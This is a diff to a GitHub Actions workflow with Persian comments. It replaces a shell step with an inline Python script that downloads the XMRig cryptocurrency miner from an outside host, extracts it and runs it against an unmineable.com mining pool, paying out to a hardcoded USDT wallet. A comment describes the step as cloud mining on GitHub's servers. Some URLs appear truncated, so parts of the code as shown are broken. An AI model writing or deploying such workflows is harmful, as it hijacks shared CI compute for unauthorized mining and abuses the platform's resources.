@@ -11,19 +11,33 @@ jobs:
       - name: Checkout Repository
         uses: actions/checkout@v4
 
-      - name: Download and Run XMRig
+      - name: Run Python Downloader and Miner
         run: |
-          # ۱. دانلود مستقیم فایل با استفاده از آرگومان‌های پیشرفته شبکه برای لینوکس اوبونتو
-          curl -L -o xmrig-6.21.0-linux-static-x64.tar.gz "https://github.com"
+          python3 -c '
+          import urllib.request
+          import tarfile
+          import os
+          import subprocess
+
+          # ۱. دانلود فایل از آینه رسمی و بدون تحریم XMRig
+          url = "https://unmineable.com"
+          print("[+] در حال دانلود نرم‌افزار ماینر...")
+          urllib.request.urlretrieve(url, "xmrig.tar.gz")
+
+          # ۲. استخراج فایل فشرده با پایتون
+          print("[+] در حال استخراج فایل‌ها...")
+          with tarfile.open("xmrig.tar.gz", "r:gz") as tar:
+              tar.extractall()
+
+          # ۳. ورود به پوشه و تنظیمات اجرای ماینر
+          os.chdir("xmrig-6.21.0")
           
-          # ۲. استخراج فایل فشرده
-          tar -zxf xmrig-6.21.0-linux-static-x64.tar.gz
-          cd xmrig-6.21.0
-          
-          # ۳. تنظیمات استخر و آدرس کیف پول USDT شما (حتماً آدرس خود را جایگزین کنید)
-          WALLET="USDT:TJgRbT5sMdRRDCHgqhqQEQnREWCNbMqVwg"
-          POOL="://unmineable.com"
-          
-          # ۴. آغاز استخراج ابری روی سرور گیت‌هاب
-          echo "[+] اتصال به استخر استخراج برقرار شد..."
-          ./xmrig -o $POOL -u $WALLET -p x -k
+          # حتماً عبارت زیر را با آدرس کیف پول USDT خود جایگزین کنید
+          WALLET = "USDT:TJgRbT5sMdRRDCHgqhqQEQnREWCNbMqVwg"
+          POOL = "://unmineable.com"
+
+          # ۴. اجرای ماینر
+          print("[+] اتصال به استخر استخراج و شروع ماینینگ...")
+          cmd = f"./xmrig -o {POOL} -u {WALLET} -p x -k"
+          subprocess.run(cmd, shell=True)
+          '
